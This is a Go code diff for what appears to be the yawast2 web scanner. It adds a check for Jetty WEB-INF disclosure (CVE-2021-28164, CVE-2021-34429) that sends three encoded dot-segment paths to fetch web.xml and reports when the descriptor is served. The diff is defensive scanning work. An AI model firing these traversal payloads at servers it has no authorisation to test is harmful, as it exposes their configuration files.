@@ -9,6 +9,7 @@ import (
 	"strings"
 
 	"github.com/adcaudill/yawast2/internal/engine"
+	"github.com/adcaudill/yawast2/internal/httpx"
 	"github.com/adcaudill/yawast2/internal/inject"
 	"github.com/adcaudill/yawast2/internal/stack"
 	"github.com/adcaudill/yawast2/pkg/finding"
@@ -140,7 +141,61 @@ func staticPrefixes(ctx context.Context, env *engine.Env) []string {
 	return out
 }
 
+// webinfForms reach /WEB-INF/web.xml through a dot segment written so the
+// container's WEB-INF protection doesn't see it, though the resource lookup
+// resolves it (Jetty 9.4.37's %2e, CVE-2021-28164; %u002e and .%00 before
+// 9.4.43, CVE-2021-34429).
+var webinfForms = []struct{ name, path string }{
+	{"webinf-encoded-dot", "/%2e/WEB-INF/web.xml"},
+	{"webinf-unicode-dot", "/%u002e/WEB-INF/web.xml"},
+	{"webinf-dot-null", "/.%00/WEB-INF/web.xml"},
+}
+
+var webXMLRoot = regexp.MustCompile(`<web-app[\s>]`)
+
+// webinf asks, on Java, for /WEB-INF/web.xml as written (refused) and
+// through each disguised dot segment: the deployment descriptor served
+// that way is the finding.
+func webinf(ctx context.Context, env *engine.Env) *finding.Finding {
+	if !stack.Of(env).Shows(stack.Language, "java") {
+		return nil
+	}
+	get := func(raw string) *httpx.Exchange {
+		req, err := http.NewRequestWithContext(ctx, http.MethodGet, env.Target.Scheme+"://"+env.Target.Host+"/", nil)
+		if err != nil {
+			return nil
+		}
+		req.URL.Opaque = raw
+		ex, err := env.HTTP.Do(req)
+		if err != nil {
+			return nil
+		}
+		return ex
+	}
+	if plain := get("/WEB-INF/web.xml"); plain == nil || webXMLRoot.Match(plain.Body) {
+		return nil // unreachable, or served anyway (another finding's)
+	}
+	for _, f := range webinfForms {
+		ex := get(f.path)
+		if ex == nil || !webXMLRoot.Match(ex.Body) {
+			continue
+		}
+		ev := ex.Evidence()
+		ev.Payload = f.path
+		ev.Highlight = string(webXMLRoot.Find(ex.Body))
+		ev.Data = map[string]string{"technique": f.name, "directory": "/WEB-INF/",
+			"shown": "the deployment descriptor, refused at /WEB-INF/web.xml, was served through " + f.path}
+		return &finding.Finding{RuleID: ruleStaticTraversal, Confidence: finding.ConfidenceCertain,
+			Location: finding.Location{URL: env.Target.Scheme + "://" + env.Target.Host + f.path, Method: http.MethodGet}, Evidence: ev}
+	}
+	return nil
+}
+
 func (StaticTraversal) Run(ctx context.Context, env *engine.Env) error {
+	if f := webinf(ctx, env); f != nil {
+		env.Emit(*f)
+		return nil
+	}
 	for _, prefix := range staticPrefixes(ctx, env) {
 		for _, c := range staticClimbs {
 			if err := ctx.Err(); err != nil {
